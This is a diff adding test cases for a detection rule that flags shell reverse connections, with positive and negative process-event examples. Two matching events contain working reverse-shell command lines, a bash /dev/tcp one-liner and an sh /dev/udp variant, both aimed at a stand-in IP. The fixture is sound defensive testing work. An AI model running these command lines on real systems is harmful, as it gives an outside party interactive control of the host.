@@ -1,0 +1,13 @@
+rule: 070936ae-c8b8-4e06-b9a3-2ba29a104908
+match:
+  - name: interactive bash reverse shell
+    event: {Image: /usr/bin/bash, CommandLine: 'bash -i >& /dev/tcp/198.51.100.7/4444 0>&1', User: www-data}
+  - name: sh -c wrapper with udp
+    event: {Image: /bin/sh, CommandLine: 'sh -c "exec 5<>/dev/udp/198.51.100.7/53; cat <&5"', User: app}
+no_match:
+  - name: bash running an ordinary script
+    event: {Image: /usr/bin/bash, CommandLine: 'bash /opt/app/backup.sh', User: root}
+  - name: /dev/tcp mentioned by an editor, not a shell
+    event: {Image: /usr/bin/vim, CommandLine: 'vim notes-on-/dev/tcp/.md', User: alice}
+  - name: shell reading /dev/null
+    event: {Image: /bin/sh, CommandLine: 'sh -c "run-job > /dev/null 2>&1"', User: root}
